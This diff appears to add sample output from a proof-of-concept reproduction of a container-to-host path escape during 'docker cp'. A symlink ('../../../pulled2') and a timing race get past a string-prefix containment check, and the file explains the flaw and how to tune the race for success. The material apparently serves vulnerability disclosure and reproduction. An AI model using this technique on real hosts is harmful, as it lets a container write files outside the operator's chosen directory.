@@ -1,0 +1,44 @@
+Representative output of a successful run.
+
+Environment (Docker Engine 29.x, Linux x86_64):
+
+  Client:  Version 29.x, API 1.55
+  Server:  Engine 29.x, runc 1.3.x, containerd 2.2.x
+
+Command:
+
+  WORK_ROOT=/tmp/copyout-escape-repro ./reproduce.sh
+
+Transcript:
+
+  [*] image            : alpine:3.21
+  [*] work root        : /tmp/copyout-escape-repro
+  [*] requested dest   : /tmp/copyout-escape-repro/pulled
+  [*] sibling (escape) : /tmp/copyout-escape-repro/pulled2
+  [*] building payload (12000 padding files)...
+  delay=0.010  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.025  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.050  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.075  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.100  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.150  cp_status=0 escaped=no  link=../../../pulled2
+  delay=0.200  cp_status=0 escaped=yes link=../../../pulled2
+
+  success=yes
+  requested_destination=/tmp/copyout-escape-repro/pulled
+  escape_marker_path=/tmp/copyout-escape-repro/pulled2/marker
+  escape_marker_value=written-by-the-container-not-the-operator
+  observed_symlink=/tmp/copyout-escape-repro/pulled/loot/payload/zztarget -> ../../../pulled2
+  docker_cp_stdout=/tmp/copyout-escape-repro/docker-cp.stdout
+  docker_cp_stderr=/tmp/copyout-escape-repro/docker-cp.stderr
+
+Reading the result:
+
+  The operator asked to copy the container's /tmp/loot tree into
+  /tmp/copyout-escape-repro/pulled. The "marker" file, however, was written to
+  the sibling /tmp/copyout-escape-repro/pulled2/marker -- outside the requested
+  destination -- because the symlink target "../../../pulled2" passed the
+  extractor's raw string-prefix containment check against ".../pulled".
+
+  The race is timing dependent: the winning delay varies between hosts and runs.
+  On a busier host, increase PAD_COUNT or let the full delay sweep run.
